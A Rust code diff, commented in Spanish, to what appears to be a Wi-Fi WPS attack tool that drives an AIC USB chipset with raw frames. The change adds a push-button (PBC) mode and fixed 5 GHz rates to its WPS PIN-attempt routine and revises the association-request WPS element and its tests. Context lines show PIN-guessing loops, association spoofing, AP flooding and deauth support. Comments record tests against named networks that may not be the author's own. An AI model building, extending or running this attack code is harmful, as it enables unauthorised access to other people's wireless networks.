@@ -189,6 +189,18 @@ const AIC_TXSTATUS_FIXED_RATE: u32 = 1 << 30;
 const AIC_TXSTATUS_NEED_CFM: u32 = 1 << 31;
 const AIC_RATE_6M_20MHZ: u32 = 4;
 
+/// `status_desc_addr` para TX crudo del probe WPS. En 2,4 GHz el rate automatico
+/// del firmware es valido y se mantiene el camino probado (solo NEED_CFM). En
+/// 5 GHz sin entrada de estacion el automatico puede elegir CCK (invalido en
+/// 5 GHz): se fuerza 6M OFDM. `force_fixed` reproduce el knob
+/// AIC_WPS_DATA_FIXED (data fija sin CFM como antes).
+fn wps_tx_status(freq: u16, force_fixed: bool, need_cfm: bool) -> u32 {
+    let mut s = 0u32;
+    if need_cfm { s |= AIC_TXSTATUS_NEED_CFM; }
+    if freq > 3000 || force_fixed { s |= AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ; }
+    s
+}
+
 fn build_msg(id: u16, dest: u16, src: u16, params: &[u8]) -> Vec<u8> {
     // Formato MEDIDO contra el driver del vendor (USBPcap):
     //   u16 len (= total-4) | u16 flags=0x0011 | u32 0 |
@@ -300,11 +312,10 @@ fn build_aic_assoc_req(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Option<&[
 /// (0x1049, Version2=2.0). El IE que anuncia el AP en su beacon NO sirve aqui
 /// (es el del registrador).
 /// IE WPS completo para AssocReq (cont.208-215): 0x1041/1044/1047/1054/
-/// 1011/103C/1008, sin 0x104A ni HT. El mínimo 0x104A/1044 es rechazado por
-/// varios APs (sagemcom: assoc_ok=false status=None); este IE sí dio assoc_ok
-/// OTA en La Fory 3H 2412. El UUID-E es determinista por BSSID/STA (el AP no
-/// lo cruza con el M1; si algún AP lo exige, se puede sobreescribir con
-/// AIC_WPS_IE_FILE).
+/// 1011/103C/1008, sin 0x104A. El minimo 0x104A/103A con VendorExt (IE
+/// estandar de hostap, 26 B) circula pero en sagemcomDEF0 rompe la asociacion
+/// (raw_assoc assoc_ok=false, cont.245), igual que el minimo 0x104A/1044.
+/// Este IE si dio assoc_ok OTA. El UUID-E es determinista por STA.
 fn build_wps_assoc_req_ie_full(sta: [u8; 6]) -> Vec<u8> {
     let mut uuid_e = [0u8; 16];
     {
@@ -323,7 +334,7 @@ fn build_wps_assoc_req_ie_full(sta: [u8; 6]) -> Vec<u8> {
     put(0x1041, &[0x00]); // Selected Registrar = false
     put(0x1044, &[0x01]); // WPS State not configured
     put(0x1047, &uuid_e); // UUID-E (determinista por STA)
-    put(0x1054, &[0x00, 0x01, 0x00, 0x50, 0xF2, 0x00, 0x01, 0x00]); // PrimaryDevType
+    put(0x1054, &[0x00, 0x01, 0x00, 0x50, 0xF2, 0x04, 0x00, 0x01]); // PrimaryDevType Computer/PC
     put(0x1011, b"UIFIPILL"); // DeviceName
     put(0x103C, &[0x03]); // RFBands 2.4+5
     put(0x1008, &0x0104u16.to_be_bytes()); // ConfigMethods LABEL|KEYPAD
@@ -1504,16 +1515,20 @@ struct WpsLink {
     sta: [u8; 6],
     ssid: Vec<u8>,
     rsn_ie: Option<Vec<u8>>,
+    /// Frecuencia del objetivo (MHz): decide el rate fijo 6M en 5 GHz.
+    freq: u16,
     stale: bool,
     assocspoof: bool,
     flood_ap: bool,
-    /// Clave privada DH reutilizada entre intentos (la sesión M1–M8 se
+    /// PBC (Push Button): M1 anuncia DevPasswordID=PBC y se usa PIN 00000000.
+    pbc: bool,
+    /// Clave privada DH reutilizada entre intentos (la sesion M1-M8 se
     /// regenera con nuevo nonce/UUID por PIN; el enlace asociado se conserva).
     privk: num_bigint::BigUint,
 }
 
 /// Envío de una trama de gestión/EAP por la vif monitor (igual que el prototipo).
-fn wps_send_data(h: &DeviceHandle<Context>, vif: u8, f: &[u8], wait_cfm: bool) -> String {
+fn wps_send_data(h: &DeviceHandle<Context>, vif: u8, f: &[u8], wait_cfm: bool, freq: u16) -> String {
     // MGMT frames (type 0) usan TXU_CNTRL_MGMT (probado cont.176/187).
     // Data/EAPOL frames no deben llevar flag MGMT, salvo el knob de prueba
     // AIC_WPS_DATA_MGMT=1 (cont.194): la única diferencia no probada es que la
@@ -1528,11 +1543,8 @@ fn wps_send_data(h: &DeviceHandle<Context>, vif: u8, f: &[u8], wait_cfm: bool) -
     let staid = if ftype == 0 || data_staid_ff { 0xFF } else { 0 };
     let data_fixed = std::env::var("AIC_WPS_DATA_FIXED").ok().as_deref() == Some("1")
         || std::path::Path::new(r"C:\Users\Public\aic_wps_data_fixed.flag").exists();
-    let status = if data_fixed && ftype != 0 {
-        AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ
-    } else {
-        AIC_TXSTATUS_NEED_CFM
-    };
+    let fixed = data_fixed && ftype != 0;
+    let status = wps_tx_status(freq, fixed, !fixed);
     let pkt = build_aic_data_packet(f, vif, staid, status, flags);
     match send_aic_data(h, &pkt, wait_cfm) {
         Ok(Some(c)) => format!("cfm(txdone={} status={})", c.tx_done(), c.status),
@@ -1678,8 +1690,8 @@ fn wps_pin_attempt(
     let mut db = vec![0u8; RX_URB_BUF];
     let bssid = link.bssid;
     let sta = link.sta;
-    let send11 = |f: &[u8]| -> String { wps_send_data(h, link.vif, f, false) };
-    let send11w = |f: &[u8]| -> String { wps_send_data(h, link.vif, f, true) };
+    let send11 = |f: &[u8]| -> String { wps_send_data(h, link.vif, f, false, link.freq) };
+    let send11w = |f: &[u8]| -> String { wps_send_data(h, link.vif, f, true, link.freq) };
     let mut rep = WpsAttemptReport::default();
     rep.pin = Some(*pin);
     if wps_cancel_requested() {
@@ -1731,7 +1743,7 @@ fn wps_pin_attempt(
         // M1 solo tras EAP-Request Expanded WSC_Start (hostap: WAIT_START).
         // En modo stale (sin Start) se mantiene el fallback diagnostico a 4 s.
         if !rep.m1 && (start_received || (link.stale && estart_at.elapsed() > Duration::from_secs(4))) {
-            let m1 = wps_session.build_m1();
+            let m1 = if link.pbc { wps_session.build_m1_pbc() } else { wps_session.build_m1() };
             m1_bytes = m1.clone();
             m1_id_used = if start_received { start_eid } else if rep.identity { identity_eid } else { eap_counter };
             let eap = build_eap_wfa(2, m1_id_used, 0x04, &m1);
@@ -2976,7 +2988,14 @@ fn main() {
         let step_timeout_ms: u64 = std::env::args().nth(8).and_then(|s| s.parse().ok()).unwrap_or(15000);
         let mut single_pin: Option<[u8; 8]> = None;
         let mut loop_start: Option<(u16, u16)> = None;
-        if pin_raw == "auto" || pin_raw.starts_with("auto:") {
+        let mut pbc_mode = false;
+        if pin_raw.eq_ignore_ascii_case("pbc") {
+            // PBC (Push Button): el registrador debe estar en ventana PBC.
+            // Se usa el device password PBC "00000000" y DevPasswordID=0x0004.
+            single_pin = Some(*b"00000000");
+            pbc_mode = true;
+            println!("AIC_WPS_PROBE pbc_mode=true (DevPasswordID=PBC, pin=00000000)");
+        } else if pin_raw == "auto" || pin_raw.starts_with("auto:") {
             if let Some(rest) = pin_raw.strip_prefix("auto:") {
                 let mut parts = rest.split(':');
                 let p1 = parts.next().and_then(|s| s.parse::<u16>().ok());
@@ -3233,8 +3252,9 @@ fn main() {
             println!("AIC_WPS_PROBE raw_assoc tx_vif={} sta={} bssid={}", sta_vif, mac_str(&sta), mac_str(&bssid));
 
             // Auth (Open System) raw
+            let mgmt_status = wps_tx_status(freq, false, true);
             let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
-            let auth_pkt = build_aic_data_packet(&auth, sta_vif, 0xFF, AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
+            let auth_pkt = build_aic_data_packet(&auth, sta_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
             let _ = send_aic_data(&h, &auth_pkt, false);
             let mut auth_resp_n: u32 = 0;
             let mut mgmt_to_us: u32 = 0;
@@ -3251,7 +3271,7 @@ fn main() {
             // AssocReq plain+RSN+WPS (cont.194: el AP responde EAP-WSC solo si la
             // Assoc lleva el IE WPS junto al RSN; cont.182 sin RSN rechazaba 12).
             let assoc_req = build_aic_assoc_req_wps_ie(bssid, sta, &ssid_bytes, rsn_ie.as_deref(), &wps_ie_use);
-            let assoc_pkt = build_aic_data_packet(&assoc_req, sta_vif, 0xFF, AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
+            let assoc_pkt = build_aic_data_packet(&assoc_req, sta_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
             let _ = send_aic_data(&h, &assoc_pkt, false);
             let mut assoc_ok = false;
             let mut assoc_status_code: Option<u16> = None;
@@ -3327,8 +3347,8 @@ fn main() {
             let data_sta = std::env::var("AIC_WPS_DATA_STA").ok().as_deref() == Some("1")
                 || std::path::Path::new(r"C:\Users\Public\aic_wps_data_sta.flag").exists();
             let data_vif = if data_sta { sta_fw_vif } else { mon_vif };
-        let send11 = |f: &[u8]| -> String { wps_send_data(&h, data_vif, f, false) };
-        let send11w = |f: &[u8]| -> String { wps_send_data(&h, data_vif, f, true) };
+        let send11 = |f: &[u8]| -> String { wps_send_data(&h, data_vif, f, false, freq) };
+        let send11w = |f: &[u8]| -> String { wps_send_data(&h, data_vif, f, true, freq) };
 
         // WpsLink (asociado por raw auth/assoc)
         let link = WpsLink {
@@ -3337,9 +3357,11 @@ fn main() {
             sta,
             ssid: ssid_bytes.clone(),
             rsn_ie: rsn_ie.clone(),
+            freq,
             stale,
             assocspoof,
             flood_ap,
+            pbc: pbc_mode,
             privk,
         };
 
@@ -4855,7 +4877,7 @@ mod tests {
         ME_CHAN_CONFIG_CFM, SCANU_START_REQ, AIC_TXDESC_LEN, build_aic_txdesc, build_aic_data_packet,
         build_aic_deauth_frame, build_aic_probe_req, build_aic_action_frame, parse_mac,
         TXU_CNTRL_MGMT, TXU_CNTRL_MGMT_ROBUST, AIC_HWQ_VO, AIC_TXSTATUS_FIXED_RATE,
-        AIC_TXSTATUS_NEED_CFM, AIC_RATE_6M_20MHZ, parse_aic_tx_cfm, MON_M,
+        AIC_TXSTATUS_NEED_CFM, AIC_RATE_6M_20MHZ, parse_aic_tx_cfm, MON_M, wps_tx_status,
         rsn_caps, rsn_akms, eapol_key_kind, target_m1_m2_observed, peer_candidate, pick_targets,
         wps_pin_checksum, dh_pubkey, dh_shared, wps_attr, wps_parse_tlvs, wps_attr_get, wps_kdf,
         rx_frames, urb_packet_at, RX_HRL,
@@ -5270,6 +5292,22 @@ mod tests {
     }
 
     #[test]
+    fn wps_tx_status_forces_fixed_6m_on_5ghz() {
+        // 2,4 GHz conserva el camino probado: solo NEED_CFM.
+        assert_eq!(wps_tx_status(2412, false, true), AIC_TXSTATUS_NEED_CFM);
+        // 5 GHz fuerza 6M OFDM para que el firmware no elija CCK (invalido alli).
+        assert_eq!(
+            wps_tx_status(5260, false, true),
+            AIC_TXSTATUS_NEED_CFM | AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ
+        );
+        // El knob AIC_WPS_DATA_FIXED mantiene su comportamiento (sin CFM).
+        assert_eq!(
+            wps_tx_status(5260, true, false),
+            AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ
+        );
+    }
+
+    #[test]
     fn aic_data_packet_usb_header_txdesc_frame_pad4() {
         let frame = [0xAA; 26];
         let pkt = build_aic_data_packet(&frame, 4, 0xFF, 0, TXU_CNTRL_MGMT);
@@ -5427,6 +5465,27 @@ mod tests {
     }
 
     #[test]
+    fn wps_assoc_ie_full_has_expected_tags_and_no_104a() {
+        let ie = build_wps_assoc_req_ie_full([0x00, 0x1d, 0x43, 0x10, 0x0e, 0x69]);
+        assert_eq!(&ie[2..6], &[0x00, 0x50, 0xF2, 0x04]);
+        let payload = &ie[6..];
+        let mut i = 0usize;
+        let mut tags = Vec::new();
+        while i + 4 <= payload.len() {
+            let tag = u16::from_be_bytes([payload[i], payload[i + 1]]);
+            let len = u16::from_be_bytes([payload[i + 2], payload[i + 3]]) as usize;
+            tags.push(tag);
+            i += 4 + len;
+        }
+        for expected in [0x1041u16, 0x1044, 0x1047, 0x1054, 0x1011, 0x103C, 0x1008] {
+            assert!(tags.contains(&expected), "falta tag 0x{expected:04X}");
+        }
+        for forbidden in [0x104Au16, 0x103A, 0x1049] {
+            assert!(!tags.contains(&forbidden), "no debe haber tag 0x{forbidden:04X}");
+        }
+    }
+
+    #[test]
     fn wps_assoc_req_ie_is_single_wrapped_enrollee_ie() {
         // hostap wps_build_assoc_req_ie(WPS_REQ_ENROLLEE): DD len 00 50 F2 04
         // + Version(0x104A)=0x10 + Request Type(0x103A)=1 + WFA VendorExt
@@ -5514,27 +5573,6 @@ mod tests {
             ..Default::default()
         };
         assert_eq!(rep.outcome(), PinAttemptOutcome::FirstHalfRejected(CFG_DEV_PWD_AUTH_FAILURE));
-    }
-
-    #[test]
-    fn wps_assoc_ie_full_has_expected_tags_and_no_104a() {
-        let ie = build_wps_assoc_req_ie_full([0x00, 0x1d, 0x43, 0x10, 0x0e, 0x69]);
-        assert_eq!(&ie[2..6], &[0x00, 0x50, 0xF2, 0x04]);
-        let payload = &ie[6..];
-        let mut i = 0usize;
-        let mut tags = Vec::new();
-        while i + 4 <= payload.len() {
-            let tag = u16::from_be_bytes([payload[i], payload[i + 1]]);
-            let len = u16::from_be_bytes([payload[i + 2], payload[i + 3]]) as usize;
-            tags.push(tag);
-            i += 4 + len;
-        }
-        for expected in [0x1041u16, 0x1044, 0x1047, 0x1054, 0x1011, 0x103C, 0x1008] {
-            assert!(tags.contains(&expected), "falta tag 0x{expected:04X}");
-        }
-        for forbidden in [0x104Au16, 0x103A, 0x1049] {
-            assert!(!tags.contains(&forbidden), "no debe haber tag 0x{forbidden:04X}");
-        }
     }
 
     #[test]
